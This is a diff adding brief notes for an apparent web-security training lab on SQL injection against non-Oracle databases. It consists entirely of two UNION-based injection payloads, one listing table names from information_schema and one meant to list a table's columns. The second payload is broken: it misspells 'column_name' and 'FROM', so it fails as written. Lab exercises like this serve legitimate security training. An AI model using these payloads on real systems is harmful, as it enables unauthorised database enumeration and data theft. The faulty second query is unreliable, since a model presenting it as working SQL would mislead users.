@@ -1,0 +1,6 @@
+Lab: SQL injection attack, listing the database contents on non-Oracle databases
+
+Payload:
+1. Listing the tables from the database: 'UNION SELECT table_name,NULL FROM information_scheme.tables--
+
+2. Listing the columns form the database: 'UNION SELECT coulum_name,NULL FORM information_scheme.columns WHERE table_name = '[USERS_TABLE]'--
